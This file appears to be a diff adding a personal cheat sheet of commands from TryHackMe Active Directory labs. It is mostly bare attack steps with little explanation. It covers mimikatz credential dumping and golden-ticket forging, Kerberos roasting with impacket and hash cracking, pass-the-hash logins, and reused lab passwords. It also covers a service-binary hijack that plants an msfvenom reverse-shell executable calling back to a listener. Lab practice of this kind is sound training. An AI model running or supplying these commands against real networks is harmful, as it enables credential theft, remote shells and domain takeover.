@@ -1,0 +1,105 @@
+https://medium.com/@hrishidevdarsan/basics-of-active-directory-4b366d59cc1c
+1)Active Directory Basics
+2)Breaching Active Directory
+3)Enumerating Active Directory
+4)AD: Basic Enumeration
+4)Lateral Movement and Pivoting
+5)Exploiting Active Directory
+6)Persisting Active Directory
+7)Credentials Harvesting
+8)game of active directory (GOAD)
+=========================================
+1)Borderlands
+2)Daily Bugle
+3)SQHell
+4)DLL HIJACKING
+5)Rabbit Store
+6)Wreath
+7)livingofftheland
+=========================================
+#Post-Exploitation Basics
+https://tryhackme.com/room/postexploit
+ssh Administrator@10.10.1.3
+powershell -ep bypass = (Start Powershell - powershell -ep bypass -ep bypasses the execution policy of powershell allowing you to easily run scripts)
+..\Downloads\powerview.ps1
+Get-NetUser | select cn
+Get-NetGroup -GroupName *admin*
+Invoke-ShareFinder
+systeminfo
+Get-Netcomputer -fulldata | select operatingsystem
+apt-get install bloodhound
+neo4j console
+powershell -ep bypass
+. .\Downloads\SharpHound.ps1
+Invoke-Bloodhound -CollectionMethod All -Domain CONTROLLER.local -ZipFileName loot.zip
+sftp Administrator@10.10.1.20 = cd downlods
+get 2030384752_loot.zip
+bloodhound
+.\mimikatz.exe
+lsadump::lsa /patch
+machine1 = crackstation
+remmina
+#cd downloads && .\mimikatz.exe
+privilege::debug
+lsadump::lsa /inject /name:krbtgt
+ kerberos::golden /user: /domain: /sid: /krbtgt: /id:
+sftp Administrator@10.10.126.99
+pull shells.exe
+=================================================================
+#Attacktive Directory
+https://olivierkonate.medium.com/attacktive-directory-tryhackme-writeup-d74dfe07ae
+enum4linux
+nmap -sT -sV -sC -A -T4 -v -p- ip
+kerbrute userenum --dc 10.10.108.44 -d spookysec.local users.txt -o usename.txt
+impacket-GetNPUsers spookysec.local/ -usersfile username.txt -request
+vim hash.txt
+john --wordlist=passwordlist.txt hash.txt
+smbclient -L '/10.10.88.195' -U svc-admin
+smbclient '//10.10.88.195/backup' -U svc-admin
+get backup_credentials.txt
+cat backup_credentials.txt | base64 -d
+impacket-secretsdump spookysec.local/backup:backup2517860@10.10.88.195
+evil-winrm -i 10.10.88.195 -u administrator -H hashofpassword
+more root.txt
+==================================================================
+#enterprise
+https://medium.com/@persecure/tryhackme-enterprise-433ff5495c6c
+nmap -sC -sV -A -T4 ip
+vim /etc/hosts = 10.10.155.158  lab.enterprice.thm enterprice.thm enterprice
+nxc smb 10.10.1.2 -u 'a' -p '' --shares
+smbclient //enterprise.thm/users = downloads all folder(recurse on = prompt false = mget *)
+tree
+go and see the file lab-admin/appdate/roaming/Microsoft/windows/powershell/psreadline = more Consolehost_history.txt
+replication:101RepAdmin123!! = vim new.txt
+crackmapexec smb 10.10.12.140 -u 'guest' -p '' --rid-brute
+crackmapexec smb 10.10.12.140 -u 'guest' -p '' --rid-brute > users.txt
+cat users.txt | grep -i SidTypeUser | awk '{print $6}' = remove LAB and /
+kerbrute userenum -d LAB.ENTERPRISE.THM --dc 10.10.12.140 users.txt
+cme smb enterprise.thm -u 'LAB-ADMIN' -p '101RepAdmin123!!'
+nxc smb 10.10.1.2 -u nik -p 'ToastyBoi!' --shares
+nxc smb 10.10.1.2 -u nik -p 'ToastyBoi!' --users
+impacket-GetUserSPNs lab.enterprise.thm/nik:'ToastyBoi!' -dc-ip 10.10.31.41 -request = kerberoasting
+python3 targetedKerberoast.py -v -d 'lab.enterprise.thm' -u 'nik' -p 'ToastyBoi!' --dc-ip 10.10.128.173
+vim hash
+hashcat -m 13100 hash /usr/share/wordlist/rockyou.txt --force
+it is valid or not let check = nxc smb 10.10.1.2 -u 'bitbucket' -p 'littleredbucket'
+cme winrm enterprise.thm -u 'bitbucket' -p 'littleredbucket'
+cme rdp enterprise.thm -u 'bitbucket' -p 'littleredbucket' = remmina
+nxc winrm 10.10.1.2 -u 'bitbucket' -p 'littleredbucket'
+xfreerdp /u:bitbucket /p:littleredbucket /v:10.10.1.2 /dynamic-resolution /cert-ignore
+BloodHound
+whoami /all =in cmd to check privileges 
+powerup.ps1 sent to windows by python server
+Import-module .\powerup.ps1 = windows priv
+Invoke-Allchecks
+sc queryex type=service status
+sc qc zerotieroneservice
+icacls "C:\Program File (x86)\Zero Tier\Zero Tier One\ZeroTier One.exe"
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.72.87 LPORT=9999 -f exe -o zeroTier.exe
+powershell
+mv .\zero.exe 'C:\Program File (x86)\Zero Tier\Zero Tier One\'
+cd 'C:\Program File (x86)\Zero Tier\Zero Tier One\'
+nc -nvlp 9999
+stop-service zerotieroneservice
+start-service zerotieroneservice
+cd C:\Users\Administrator\desktop = dir
